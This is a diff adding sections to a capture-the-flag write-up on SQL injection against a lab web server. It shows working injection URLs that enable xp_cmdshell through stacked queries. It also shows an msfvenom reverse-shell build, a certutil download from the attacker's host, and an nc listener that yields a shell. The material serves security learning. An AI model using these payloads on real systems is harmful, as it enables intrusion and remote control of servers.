@@ -375,6 +375,9 @@ $query = "SELECT * FROM tbl_ornaments WHERE colour = 'Green'";
 $result = sqlsrv_query($conn, $query);
 ```
 
+![image](https://github.com/JoeyTaubert/Cyber-CTFs/assets/71150744/136e9d36-bb73-4837-a099-e81c8b73f34d)
+
+
 It is useful to find this so we can understand how our user input is gathered. In this case, we can see how the variable `colour` is obtained:
 ```
 // Retrieve the GET parameter and save it as a variable
@@ -390,7 +393,7 @@ A basic payload is as follows:
 ```
 SELECT * FROM tbl_ornaments WHERE colour = '' OR 1=1 --'
 ```
->💡 We are saying to select all columns from the table where the row's entry for `colour` is `''` or `1=1`. Because `1=1` always equates to `TRUE`, each row of the table will print.
+>💡 We are saying to select all columns from the table where the row's entry for `colour` is `''` or `1=1`. Because `1=1` always equates to `TRUE`, each row of the table will print. Also, `--` comments out the rest of the line. This comes into play when we need to get rid of a trailing single quote.
 
 Using `1=1` is something that you must be cautious about, as it is easy to overlook the scope of the statement. For example, if you are updating a database, you could accidentally update the value for a certain column on EVERY row.
 
@@ -409,7 +412,7 @@ By altering the URL, we can try different user input. We can also generate error
 ![image](https://github.com/JoeyTaubert/Cyber-CTFs/assets/71150744/22863cf9-0b43-4a12-b173-02a42f880afc)
 
 ![image](https://github.com/JoeyTaubert/Cyber-CTFs/assets/71150744/27cabb6c-3294-46a3-b616-934fa1625e6e)
->💡 Errors like this can be crucial for understanding the inner-workings of this system.
+>💡 Errors like this can be crucial for understanding the inner-workings of this system. For example, we can see that we are interacting with a Microsoft SQL Server. 
 
 Based on this information, we can visualize what the code probably looks like:
 ```
@@ -422,8 +425,78 @@ $sql = "SELECT name FROM gifts WHERE age = '$age' AND interests = '$interests' A
 $result = sqlsrv_query($conn, $sql);
 ```
 
+The following payload will dump the entire table:
+
+![image](https://github.com/JoeyTaubert/Cyber-CTFs/assets/71150744/bddf700d-e8f0-4f3e-a492-411f4c1beb99)
 
 
+## Stacked Queries
+We can use **stacked queries** to call **stored procedures**, which are functions within the database management system. One such **stored procedure** in the Microsoft SQL Server is called **xp_cmdshell**. It is a system-extended stored procedure that enables the execution of OS commands.
+>💡 While usually disabled on production servers, if the database user is in the **sysadmin** fixed server role (or have the `ALTER SETTINGS` permission), we can manually enable **xp_cmdshell**. 
+
+By stacking the following queries, we can try to enable **xp_cmdshell**:
+
+![image](https://github.com/JoeyTaubert/Cyber-CTFs/assets/71150744/a25fab37-1f4b-43e7-bf3d-c628d0d7bba3)
+
+In the URL bar, it would look like this:
+```
+http://10.10.200.162/giftresults.php?age='; EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; --
+```
+>💡 Due to the nature of this approach, it is hard to determine if it actually worked or not. This is because the injection takes place outside of the original query. 
+<br>>💡 If successful, we can now execute OS commands using the `EXEC` statement.
+
+
+## MSFvenom
+We can utilize MSFvenom to create a payload that will offer us a more typical shell as opposed to our SQLi "shell". We will use the payload to create a reverse shell connection back to our listener. 
+
+To create the payload:
+```
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=YOUR.IP.ADDRESS.HERE LPORT=4444 -f exe -o reverse.exe
+```
+
+To host the payload:
+```
+python3 -m http.server 8000
+```
+>💡 Ensure that the web server is hosted in the same directory as the new file, `reverse.exe`.
+
+Our final SQLi payload is:
+```
+http://10.10.200.162/giftresults.php?age='; EXEC xp_cmdshell 'certutil -urlcache -f http://10.6.121.57:8000/reverse.exe C:\Windows\Temp\reverse.exe'; --
+```
+>💡 This will attempt to call the `certutil` program, which will download the `reverse.exe` program from our webserver. This is also where we can check if we successfully enabled `xp_cmdshell`.
+
+Request on the local web server, confirming that we successfully enabled `xp_cmdshell`:
+
+![image](https://github.com/JoeyTaubert/Cyber-CTFs/assets/71150744/d34921a9-626f-4a40-a069-694843c9c200)
+
+
+Now, all that is left to do is to open a listener and execute `reverse.exe` on the remote system. To open a listener:
+```
+nc -nlvp 4444
+```
+
+To execute `reverse.exe`, we use the following SQLi payload:
+```
+http://10.10.200.162/giftresults.php?age='; EXEC xp_cmdshell 'C:\Windows\Temp\reverse.exe'; --
+```
+
+And we now have a real shell on the system:
+
+![image](https://github.com/JoeyTaubert/Cyber-CTFs/assets/71150744/43293bdc-2088-4e88-8743-7ca22b5ab07b)
+
+
+The rest of the challenge involves looking through files for flags and information. In the **Administrator**'s `Desktop` folder, there is a .bat file that will restore the website and reveal a flag.
+
+## TLDR
+Most websites utilize databases to store information. This makes them great attack vectors, both due to the fact that the database is where the information is stored, and because databases usually have an associated user that we can compromise. 
+
+**Stored procedures** are functions within the database management system that can be called upon, sometimes with parameters, which will then execute some function. We used the `xp_cmdshell** stored procedure to execute OS commands.
+
+**Stacked queries** are when we send over multiple SQL statements (separated by semicolons) under a single execution context. When stacked queries are used during an SQL injection attack, it is important to remember that you will only see output from the first SQL statement in the stack.  We used stacked queries to enable `xp_cmdshell`. 
+
+# Day 11 - Jingle Bells, Shadow Spells (Active Directory)
+When it comes to IT in the enterprise, Active Directory is usually at the core. AD contains all objects such as users, groups, and computers. AD also 
 
 
 # Day # - Title
